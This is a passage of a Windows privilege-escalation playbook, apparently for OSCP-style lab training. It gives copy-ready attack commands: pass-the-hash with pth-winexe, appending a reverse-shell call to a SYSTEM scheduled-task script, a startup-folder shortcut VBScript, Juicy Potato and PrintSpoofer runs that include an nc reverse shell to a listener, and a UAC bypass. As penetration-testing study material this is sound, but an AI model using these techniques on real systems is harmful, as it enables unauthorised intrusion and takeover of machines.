+<p>We can use a modified version of winexe, pth-winexe to spawn a command prompt using the admin user’s hash.</p>
+<ol>
+<li>Extract the admin hash from the SAM in the previous step.</li>
+<li>Use the hash with pth-winexe to spawn a command prompt:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># pth-winexe -U 'admin%aad3b435b51404eeaad3b435b51404ee:a9fdfa038c4b75ebc76dc855dd74f0da' //192.168.1.22 cmd.exe</span></span>
+</code></pre>
+<ol start="3">
+<li>Use the hash with pth-winexe to spawn a SYSTEM level command prompt:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># pth-winexe --system -U 'admin%aad3b435b51404eeaad3b435b51404ee:a9fdfa038c4b75ebc76dc855dd74f0da' //192.168.1.22 cmd.exe</span></span>
+</code></pre>
+<h2 id="scheduled-tasks"><mark style="color:red;">Scheduled Tasks</mark></h2>
+<p>List all scheduled tasks your user can see:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> schtasks /query /fo LIST /v</span></span>
+</code></pre>
+<p>In PowerShell:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>PS> Get-ScheduledTask | where {$_.TaskPath -notlike "\Microsoft*"} | ft TaskName,TaskPath,State</span></span>
+</code></pre>
+<p>Often we have to rely on other clues, such as finding a script or log file that indicates a scheduled task is being run.</p>
+<ol>
+<li>In the C:\DevTools directory, there is a PowerShell script called “CleanUp.ps1”. View the script:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> type C:\DevTools\CleanUp.ps1</span></span>
+</code></pre>
+<ol start="2">
+<li>This script seems like it is running every minute as the SYSTEM user. We can check our privileges on this script using accesschk.exe:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> C:\PrivEsc\accesschk.exe /accepteula -quvw user C:\DevTools\CleanUp.ps1</span></span>
+</code></pre>
+<p>It appears we have the ability to write to this file.</p>
+<ol start="3">
+<li>Backup the script:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy C:\DevTools\CleanUp.ps1 C:\Temp\</span></span>
+</code></pre>
+<ol start="4">
+<li>Start a listener on Kali.</li>
+<li>Use echo to append a call to our reverse shell executable to the end of the script:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> echo C:\PrivEsc\reverse.exe >> C:\DevTools\CleanUp.ps1</span></span>
+</code></pre>
+<ol start="6">
+<li>Wait for the scheduled task to run (it should run every minute) to complete the exploit.</li>
+</ol>
+<h2 id="insecure-gui-apps-citrix-method"><mark style="color:red;">Insecure GUI Apps (Citrix Method)</mark></h2>
+<p>In earlier versions of Windows, it was possible for users to be authorized to run certain GUI applications with administrative privileges. There are typically multiple ways to generate command prompts from within GUI applications, including using built-in Windows functionality. As the parent process runs with administrative privileges, any command prompts generated will also be executed with these privileges. This technique is often referred to as the "Citrix Method" because it uses many of the same methods employed to escape from Citrix environments.</p>
+<ol>
+<li>Log into the Windows VM using the GUI with the “user” account.</li>
+<li>Double click on the “AdminPaint” shortcut on the Desktop.</li>
+<li>Open a command prompt and run:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> tasklist /V | findstr mspaint.exe</span></span>
+</code></pre>
+<p>Note that mspaint.exe is running with admin privileges.</p>
+<ol start="4">
+<li>In Paint, click File, then Open.</li>
+<li>In the navigation input, replace the contents with:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>file://c:/windows/system32/cmd.exe</span></span>
+</code></pre>
+<ol start="6">
+<li>Press Enter. A command prompt should open running with admin privileges.</li>
+</ol>
+<h2 id="startup-apps"><mark style="color:red;">Startup Apps</mark></h2>
+<p>Each user can define apps that start when they log in, by placing shortcuts to them in a specific directory. Windows also has a startup directory for apps that should start for all users: <strong>C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp</strong> If we can create files in this directory, we can use our reverse shell executable and escalate privileges when an admin logs in.</p>
+<p>Note that shortcut files (.lnk) must be used. The following VBScript can be used to create a shortcut file:</p>
+<p><strong>CreateShortcut.vbs</strong></p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="visual-basic"><code><span class="line"><span style="color:#D73A49">Set </span><span style="color:#24292E">oWS </span><span style="color:#D73A49">=</span><span style="color:#24292E"> WScript.</span><span style="color:#005CC5">CreateObject</span><span style="color:#24292E">(</span><span style="color:#032F62">"WScript.Shell"</span><span style="color:#24292E">)</span></span>
+<span class="line"><span style="color:#24292E">sLinkFile </span><span style="color:#D73A49">=</span><span style="color:#032F62"> "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\reverse.lnk"</span></span>
+<span class="line"><span style="color:#D73A49">Set </span><span style="color:#24292E">oLink </span><span style="color:#D73A49">=</span><span style="color:#24292E"> oWS.</span><span style="color:#6F42C1">CreateShortcut</span><span style="color:#24292E">(sLinkFile)</span></span>
+<span class="line"><span style="color:#24292E">oLink.TargetPath </span><span style="color:#D73A49">=</span><span style="color:#032F62"> "C:\PrivEsc\reverse.exe"</span></span>
+<span class="line"><span style="color:#24292E">oLink.Save</span></span>
+</code></pre>
+<ol>
+<li>Use accesschk.exe to check permissions on the StartUp directory:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -d "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"</span></span>
+</code></pre>
+<ol start="2">
+<li>Note that the BUILTIN\Users group has write access to this directory.</li>
+<li>Create a file CreateShortcut.vbs with the VBScript provided in a previous slide. Change file paths if necessary.</li>
+<li>Run the script using cscript:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> cscript CreateShortcut.vbs</span></span>
+</code></pre>
+<ol start="5">
+<li>Start a listener on Kali, then log in as the admin user to trigger the exploit.</li>
+</ol>
+<h2 id="installed-applications"><mark style="color:red;">Installed Applications</mark></h2>
+<p>Most privilege escalations relating to installed applications are based on misconfigurations we have already covered. Still, some privilege escalations results from things like buffer overflows, so knowing how to identify installed applications and known vulnerabilities is still important.</p>
+<p>Manually enumerate all running programs:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> tasklist /v</span></span>
+</code></pre>
+<p>We can also use Seatbelt to search for nonstandard processes:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\seatbelt.exe NonstandardProcesses</span></span>
+</code></pre>
+<p>winPEAS also has this ability (note the misspelling):</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor procesinfo</span></span>
+</code></pre>
+<p>Once you find an interesting process, try to identify its version. You can try running the executable with /? or -h, as well as checking config or text files in the Program Files directory. Use Exploit-DB to search for a corresponding exploit. Some exploits contain instructions, while others are code that you will need to compile and run.</p>
+<h2 id="hot-potato"><mark style="color:red;">Hot Potato</mark></h2>
+<blockquote>
+<p>Historical general-lab example: this spoofing/relay technique is outside the <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide#exam-restrictions">current exam baseline</a>. <a href="#setup-hot-potato">Source preparation</a> is optional and does not run it.</p>
+</blockquote>
+<p>Hot Potato is the name of an attack that uses a spoofing attack along with an NTLM relay attack to gain SYSTEM privileges. The attack tricks Windows into authenticating as the SYSTEM user to a fake HTTP server using NTLM. The NTLM credentials then get relayed to SMB in order to gain command execution. This attack works on Windows 7, 8, early versions of Windows 10, and their server counterparts.</p>
+<blockquote>
+<p><strong>Note:</strong>
+These steps are for Windows 7</p>
+</blockquote>
+<ol>
+<li>Copy the potato.exe exploit executable over to Windows.</li>
+<li>Start a listener on Kali.</li>
+<li>Run the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>.\potato.exe -ip 192.168.1.33 -cmd "C:\PrivEsc\reverse.exe" -enable_httpserver true -enable_defender true -enable_spoof true -enable_exhaust true</span></span>
+</code></pre>
+<ol start="4">
+<li>Wait for a Windows Defender update, or trigger one manually.</li>
+</ol>
+<h2 id="service-accounts-rotten-potato--juicy-potato"><mark style="color:red;">Service Accounts (Rotten Potato / Juicy Potato)</mark></h2>
+<h3 id="rotten-potato"><mark style="color:blue;">Rotten Potato</mark></h3>
+<p>The original Rotten Potato exploit was identified in 2016. Service accounts could intercept a SYSTEM ticket and use it to impersonate the SYSTEM user. This was possible because service accounts usually have the “SeImpersonatePrivilege” privilege enabled.</p>
+<h3 id="juicy-potato"><mark style="color:blue;">Juicy Potato</mark></h3>
+<p>Juicy Potato works in the same way as Rotten Potato, but the authors did extensive research and found many more ways to exploit. </p>
+<p>Juicy Potato is available here: </p>
+<p><a href="https://github.com/ohpe/juicy-potato">Open resource</a></p>
+<p><a href="/oscp/playbook/assets/juicy-potato-master.zip">Source attachment</a></p>
+<blockquote>
+<p><strong>Note:</strong>
+These steps are for Windows 7</p>
+</blockquote>
+<ol>
+<li>Copy PSExec64.exe and the JuicyPotato.exe exploit executable over to Windows.</li>
+<li>Start a listener on Kali.</li>
+<li>Using an administrator command prompt, use PSExec64.exe to trigger a reverse shell running as the Local Service service account:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> C:\PrivEsc\PSExec64.exe -i -u "nt authority\local service" C:\PrivEsc\reverse.exe</span></span>
+</code></pre>
+<ol start="4">
+<li>Start another listener on Kali.</li>
+<li>Now run the JuicyPotato exploit to trigger a reverse shell running with SYSTEM privileges:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> C:\PrivEsc\JuicyPotato.exe -l 1337 -p C:\PrivEsc\reverse.exe -t * -c {03ca98d6-ff5d-49b8-abc6-03dd84127020}</span></span>
+</code></pre>
+<ol start="6">
+<li>If the CLSID ({03ca...) doesn’t work for you, either check this list or run the <strong>GetCLSID.ps1 PowerShell script</strong>.: </li>
+</ol>
+<p><a href="https://github.com/ohpe/juicy-potato/blob/master/CLSID/README.md">Open resource</a></p>
+<h3 id="seimpersonateprivilege"><mark style="color:blue;">SeImpersonatePrivilege</mark></h3>
+<p>An impersonation path needs a suitable privileged authentication/token source, a compatible trigger and the required token/process rights. An enabled privilege alone is not an exploit, and a Windows access token is not a Kerberos ticket.</p>
+<p>Choose a method only after matching its actual Windows build, service/pipe/COM prerequisites and tool behavior. PrintSpoofer is not a universal replacement for JuicyPotato on every recent build.</p>
+<h4 id="access-token-abuse">Access Token Abuse</h4>
+<p><code>SeImpersonatePrivilege</code> or <code>SeAssignPrimaryTokenPrivilege</code> can enable specific token operations when the selected method's other conditions hold. Verify the returned identity and integrity level rather than equating a listed privilege with SYSTEM.</p>
+<ul>
+<li>Windows CLSIDs: <a href="http://ohpe.it/juicy-potato/CLSID/">http://ohpe.it/juicy-potato/CLSID/</a></li>
+</ul>
+<p><a id="juicypotato---all-older-versions-of-windows"></a></p>
+<h4 id="juicypotato---supported-legacy-builds-and-a-verified-clsid"><mark style="color:yellow;">JuicyPotato - supported legacy builds and a verified CLSID</mark></h4>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#6A737D"># edit nc.bat with correct params and transfer to remote host</span></span>
+<span class="line"><span style="color:#24292E">cmd</span><span style="color:#D73A49">></span><span style="color:#24292E"> whoami </span><span style="color:#D73A49">/</span><span style="color:#24292E">priv</span></span>
+<span class="line"><span style="color:#24292E">cmd</span><span style="color:#D73A49">></span><span style="color:#005CC5"> JuicyPotato.exe</span><span style="color:#D73A49"> -</span><span style="color:#24292E">p C:\PATH\</span><span style="color:#005CC5">PAYLOAD.exe</span><span style="color:#D73A49"> -</span><span style="color:#24292E">l PORT </span><span style="color:#D73A49">-</span><span style="color:#24292E">t </span><span style="color:#D73A49">*</span><span style="color:#D73A49"> -</span><span style="color:#24292E">c CLSID</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#6A737D"># Exploit failed - incorrect CLSID</span></span>
+<span class="line"><span style="color:#24292E">Testing {4991D34B</span><span style="color:#D73A49">-</span><span style="color:#24292E">80A1</span><span style="color:#D73A49">-</span><span style="color:#005CC5">4291</span><span style="color:#D73A49">-</span><span style="color:#24292E">B697</span><span style="color:#D73A49">-</span><span style="color:#005CC5">000000000000</span><span style="color:#24292E">} </span><span style="color:#005CC5">443</span></span>
+<span class="line"><span style="color:#24292E">COM </span><span style="color:#D73A49">-></span><span style="color:#24292E"> recv failed with error: </span><span style="color:#005CC5">10038</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#6A737D"># Exploit worked - correct CLSID</span></span>
+<span class="line"><span style="color:#24292E">Testing {9B1F122C</span><span style="color:#D73A49">-</span><span style="color:#005CC5">2982</span><span style="color:#D73A49">-</span><span style="color:#24292E">4e91</span><span style="color:#D73A49">-</span><span style="color:#24292E">AA8B</span><span style="color:#D73A49">-</span><span style="color:#24292E">E071D54F2A4D} </span><span style="color:#005CC5">443</span></span>
+<span class="line"><span style="color:#24292E">[</span><span style="color:#D73A49">+</span><span style="color:#24292E">] authresult </span><span style="color:#005CC5">0</span></span>
+<span class="line"><span style="color:#24292E">{9B1F122C</span><span style="color:#D73A49">-</span><span style="color:#005CC5">2982</span><span style="color:#D73A49">-</span><span style="color:#24292E">4e91</span><span style="color:#D73A49">-</span><span style="color:#24292E">AA8B</span><span style="color:#D73A49">-</span><span style="color:#24292E">E071D54F2A4D};NT AUTHORITY\SYSTEM</span></span>
+<span class="line"><span style="color:#24292E">[</span><span style="color:#D73A49">+</span><span style="color:#24292E">] CreateProcessWithTokenW OK</span></span>
+</code></pre>
+<h4 id="printspoofer---windows-10-and-server-20162019"><mark style="color:yellow;">PrintSpoofer - Windows 10 and Server 2016/2019</mark></h4>
+<p><strong>PrintSpoofer.exe</strong> is available here: </p>
+<p><a href="https://github.com/itm4n/PrintSpoofer">Open resource</a></p>
+<ul>
+<li>Leverages the Print Spooler service to get a SYSTEM token, then run a custom command</li>
+</ul>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># spawn a SYSTEM command prompt</span></span>
+<span class="line"><span>cmd> printspoofer.exe -i -c cmd</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span># get a SYSTEM reverse shell</span></span>
+<span class="line"><span>cmd> printspoofer.exe -c "C:\temp\nc.exe [LHOST] [LPORT] -e cmd.exe"</span></span>
+</code></pre>
+<h2 id="port-forwarding"><mark style="color:red;">Port Forwarding</mark></h2>
+<p>Use this when Windows can initiate SSH to Kali but Kali needs a connection to a service reachable from that Windows host. Complete <a href="/oscp/playbook/reference/transfer-files/#config-kali-ssh">Kali SSH endpoint preparation</a>; forwarding must be allowed by that endpoint's policy. Use a free high port on Kali rather than enabling root SSH login.</p>
+<p>From Windows, keep the tunnel process running. Here USER is the ordinary Kali SSH account; verify the host key fingerprint shown by Plink:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">plink.exe -ssh -N -R 1445:127.0.0.1:445 USER</span><span style="color:#D73A49">@</span><span style="color:#24292E">LHOST</span></span>
+</code></pre>
+<p>On Kali, check the loopback listener:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">ss</span><span style="color:#005CC5"> -ltn</span><span style="color:#032F62"> '( sport = :1445 )'</span></span>
+</code></pre>
+<p>For the existing SMB service-execution method, use a Windows identity whose service/share rights have already been validated. DOMAIN/USER in this command is that Windows identity, not the Kali SSH account:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">impacket-psexec</span><span style="color:#005CC5"> -port</span><span style="color:#005CC5"> 1445</span><span style="color:#032F62"> 'DOMAIN/USER@127.0.0.1'</span></span>
+</code></pre>
+<p>The password is prompted. A listener proves only local binding; the remote service and account must still permit the operation. Stop the Plink process when finished. Do not toggle target firewalls or stop unrelated Kali services to manufacture this path. For other transports, use the <a href="/oscp/reference/07-pivoting-tunneling/01-tunneling-and-port-forwarding/">existing pivoting procedure</a>.</p>
+<h2 id="getsystem-named-pipes--token-duplication"><mark style="color:red;">getsystem (Named Pipes &#x26; Token Duplication)</mark></h2>
+<h3 id="access-tokens"><mark style="color:blue;">Access Tokens</mark></h3>
+<p>Access Tokens are special objects in Windows which store a user’s identity and privileges. Primary Access Token – Created when the user logs in, bound to the current user session. When a user starts a new process, their primary access token is copied and attached to the new process. Impersonation Access Token – Created when a process or thread needs to temporarily run with the security context of another user.</p>
+<h3 id="token-duplication"><mark style="color:blue;">Token Duplication</mark></h3>
+<p>Windows allows processes/threads to duplicate their access tokens. An impersonation access token can be duplicated into a primary access token this way. If we can inject into a process, we can use this functionality to duplicate the access token of the process, and spawn a separate process with the same privileges.</p>
+<h3 id="named-pipes"><mark style="color:blue;">Named Pipes</mark></h3>
+<p>You may be already familiar with the concept of a “pipe” in Windows &#x26; Linux:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> systeminfo | findstr Windows</span></span>
+</code></pre>
+<p>A named pipe is an extension of this concept. A process can create a named pipe, and other processes can open the named pipe to read or write data from/to it. The process which created the named pipe can impersonate the security context of a process which connects to the named pipe.</p>
+<h3 id="getsystem"><mark style="color:blue;">getsystem</mark></h3>
+<p>The “getsystem” command in Metasploit’s Meterpreter shell has an almost mythical status. By running this simple command, our privileges are almost magically elevated to that of the SYSTEM user. What does it actually do?</p>
+<p>The source code for the getsystem command can be found here: </p>
+<p><a href="https://github.com/rapid7/metasploit-payloads/tree/master/c/meterpreter/source/extensions/priv">Open resource</a></p>
+<p>Three files are worth looking through: elevate.c, namedpipe.c, and tokendup.c There are 3 techniques getsystem can use to “get system”.</p>
+<p>getsystem was designed as a tool to escalate privileges from a local admin to SYSTEM. The Named Pipe techniques require local admin permissions. The Token Duplication technique only requires the SeDebugPrivilege privilege, but is also limited to x86 architectures. getsystem should not be thought of as a user -> admin privilege escalation method in modern systems.</p>
+<h4 id="named-pipe-impersonation-in-memoryadmin"><mark style="color:yellow;">Named Pipe Impersonation (In Memory/Admin)</mark></h4>
+<p>Creates a named pipe controlled by Meterpreter. Creates a service (running as SYSTEM) which runs a command that interacts directly with the named pipe. Meterpreter then impersonates the connected process to get an impersonation access token (with the SYSTEM security context). The access token is then assigned to all subsequent Meterpreter threads, meaning they run with SYSTEM privileges.</p>
+<h4 id="named-pipe-impersonation-dropperadmin"><mark style="color:yellow;">Named Pipe Impersonation (Dropper/Admin)</mark></h4>
+<p>Very similar to Named Pipe Impersonation (In Memory/Admin). Only difference is a DLL is written to disk, and a service created which runs the DLL as SYSTEM. The DLL connects to the named pipe.</p>
+<h4 id="token-duplication-in-memoryadmin"><mark style="color:yellow;">Token Duplication (In Memory/Admin)</mark></h4>
+<p>This technique requires the “SeDebugPrivilege”. It finds a service running as SYSTEM which it injects a DLL into. The DLL duplicates the access token of the service and assigns it to Meterpreter. Currently this only works on x86 architectures. This is the only technique that does not have to create a service, and operates entirely in memory.</p>
+<h2 id="user-privileges"><mark style="color:red;">User Privileges</mark></h2>
+<p>In Windows, user accounts and groups can be assigned specific “privileges”. These privileges grant access to certain abilities. Some of these abilities can be used to escalate our overall privileges to that of SYSTEM. Highly detailed paper: </p>
+<p><a href="https://github.com/hatRiot/token-priv">Open resource</a></p>
+<p>The whoami command can be used to list our user’s privileges, using the /priv option: </p>
+<p><code>whoami /priv</code> </p>
+<p>Note that “disabled” in the state column is irrelevant here. If the privilege is listed, your user has it.</p>
+<p><a id="seassignprimaryprivilege"></a></p>
+<h3 id="seassignprimarytokenprivilege"><mark style="color:blue;">SeAssignPrimaryTokenPrivilege</mark></h3>
+<p>The SeAssignPrimaryPrivilege is similar to SeImpersonatePrivilege. It enables a user to assign an access token to a new process. Again, this can be exploited with the Juicy Potato exploit.</p>
+<h3 id="sebackupprivilege"><mark style="color:blue;">SeBackupPrivilege</mark></h3>
+<p>The SeBackupPrivilege grants read access to all objects on the system, regardless of their ACL. Using this privilege, a user could gain access to sensitive files, or extract hashes from the registry which could then be cracked or used in a pass-the-hash attack.</p>
+<h3 id="serestoreprivilege"><mark style="color:blue;">SeRestorePrivilege</mark></h3>
+<p>The SeRestorePrivilege grants write access to all objects on the system, regardless of their ACL. There are a multitude of ways to abuse this privilege: </p>
+<ul>
+<li>Modify service binaries. </li>
+<li>Overwrite DLLs used by SYSTEM processes </li>
+<li>Modify registry settings.</li>
+</ul>
+<h3 id="setakeownershipprivilege"><mark style="color:blue;">SeTakeOwnershipPrivilege</mark></h3>
+<p>The SeTakeOwnershipPrivilege lets the user take ownership over an object (the WRITE_OWNER permission). Once you own an object, you can modify its ACL and grant yourself write access. The same methods used with SeRestorePrivilege then apply.</p>
+<h3 id="other-privileges-more-advanced"><mark style="color:blue;">Other Privileges (More Advanced)</mark></h3>
+<ul>
+<li>SeTcbPrivilege</li>
+<li>SeCreateTokenPrivilege</li>
+<li>SeLoadDriverPrivilege</li>
+<li>SeDebugPrivilege (used by getsystem)</li>
+</ul>
+<h2 id="uac-bypass"><mark style="color:red;">UAC BYPASS</mark></h2>
+<p><a href="https://github.com/CsEnox/EventViewer-UACBypass">Open resource</a></p>
+<h3 id="eventviewer-uacbypass"><mark style="color:blue;">EventViewer-UACBypass</mark></h3>
+<h4 id="usage">Usage</h4>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>PS C:\Windows\Tasks> Import-Module .\Invoke-EventViewer.ps1</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>PS C:\Windows\Tasks> Invoke-EventViewer </span></span>
+<span class="line"><span>[-] Usage: Invoke-EventViewer commandhere</span></span>
+<span class="line"><span>Example: Invoke-EventViewer cmd.exe</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>PS C:\Windows\Tasks> Invoke-EventViewer cmd.exe</span></span>
+<span class="line"><span>[+] Running</span></span>
+<span class="line"><span>[1] Crafting Payload</span></span>
+<span class="line"><span>[2] Writing Payload</span></span>
+<span class="line"><span>[+] EventViewer Folder exists</span></span>
+<span class="line"><span>[3] Finally, invoking eventvwr</span></span>
+</code></pre>
+<!-- tool-preparation-start -->
+<h2 id="prepare-tools-used-on-this-page">Prepare tools used on this page</h2>
+<p>Run setup on Kali after <a href="/oscp/playbook/reference/tools/#1-prepare-the-workspace">preparing the shared workspace</a>. Skip a clone when its checkout already exists; review/update it deliberately rather than cloning over it. Operational commands remain in the sections above.</p>
+<!-- tool-setup {"name": "Windows Exploit Suggester Next Generation", "stage": "kali", "tier": "optional", "packages": []} -->
+<details id="note-option-8">
+<summary>Prepare Windows Exploit Suggester Next Generation</summary>
+<p><a id="setup-windows-exploit-suggester-next-generation"></a></p>
+<p>Runs on Kali. Definition update needs Internet access; host analysis uses a separately collected systeminfo file. <a href="https://github.com/bitsadmin/wesng">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/bitsadmin/wesng.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/wesng"</span></span>
+<span class="line"><span style="color:#005CC5">cd</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/wesng"</span></span>
+<span class="line"><span style="color:#6F42C1">python3</span><span style="color:#032F62"> wes.py</span><span style="color:#005CC5"> --update</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">python3</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/wesng/wes.py"</span><span style="color:#005CC5"> --help</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "PrivescCheck", "stage": "windows", "tier": "baseline", "packages": []} -->
+<details id="note-option-9">
+<summary>Prepare PrivescCheck</summary>
+<p><a id="setup-privesccheck"></a></p>
+<p>Runs in Windows PowerShell on the target. Download the standalone release, not an incomplete development source tree. File presence is not target execution validation. <a href="https://github.com/itm4n/PrivescCheck">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://github.com/itm4n/PrivescCheck/releases/latest/download/PrivescCheck.ps1</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/PrivescCheck.ps1"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/PrivescCheck.ps1"</span></span>
+<span class="line"><span style="color:#6F42C1">head</span><span style="color:#005CC5"> -n</span><span style="color:#005CC5"> 3</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/PrivescCheck.ps1"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "AccessChk", "stage": "windows", "tier": "baseline", "packages": []} -->
+<details id="note-option-10">
+<summary>Prepare AccessChk</summary>
+<p><a id="setup-accesschk"></a></p>
+<p>Windows native binaries. Keep the extracted package and select accesschk.exe for x86 or accesschk64.exe for x64; read the bundled EULA. <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/accesschk">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://download.sysinternals.com/files/AccessChk.zip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/AccessChk.zip"</span></span>
+<span class="line"><span style="color:#6F42C1">unzip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/AccessChk.zip"</span><span style="color:#005CC5"> -d</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/accesschk"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/accesschk/accesschk64.exe"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Our native AD / host helpers", "stage": "windows", "tier": "optional", "packages": [], "usage": "first-pass-choose-a-finding-to-verify"} -->
+<details id="note-option-11">
+<summary>Prepare Our native AD / host helpers</summary>
+<p><a id="setup-our-native-ad-host-helpers"></a></p>
+<p>Windows PowerShell 5.1. The repository requires authorized GitHub access; authenticate on Kali when prompted. If you already have a local checkout, use it instead of cloning again. Preserve native/scripts/ad-map and the module; transfer the directory, not only the entry script. <a href="https://github.com/ArmaanLeg3nd/OSCP-Exploitation-Reference/tree/main/scripts/ad-map">Upstream</a>.</p>
